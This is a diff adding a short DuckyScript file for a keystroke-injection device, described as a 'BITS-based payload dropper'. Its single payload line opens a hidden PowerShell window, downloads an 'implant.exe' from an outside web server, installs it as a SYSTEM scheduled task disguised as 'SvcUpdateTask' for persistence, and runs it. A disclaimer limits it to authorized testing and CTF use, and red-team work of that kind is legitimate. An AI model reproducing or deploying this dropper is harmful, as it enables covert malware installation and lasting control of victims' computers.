@@ -1,0 +1,13 @@
+REM dropper.dd — BITS-based payload dropper with schtasks persistence
+REM Config: edit WEBSERVER and PAYLOAD in the STRING lines below.
+REM FOR AUTHORIZED TESTING AND CTF ENVIRONMENTS ONLY.
+
+DEFAULT_DELAY 100
+JITTER 30
+
+REM Open hidden PS via Win+R
+GUI r
+DELAY 700
+STRING powershell -WindowStyle Hidden -NonInteractive -Command "Start-BitsTransfer -Source 'http://192.168.1.1:8000/implant.exe' -Destination \"$env:TEMP\implant.exe\";schtasks /create /tn SvcUpdateTask /tr \"\"\"$env:TEMP\implant.exe\"\"\" /sc onlogon /ru SYSTEM /f 2>$null;& \"$env:TEMP\implant.exe\""
+ENTER
+LED_G
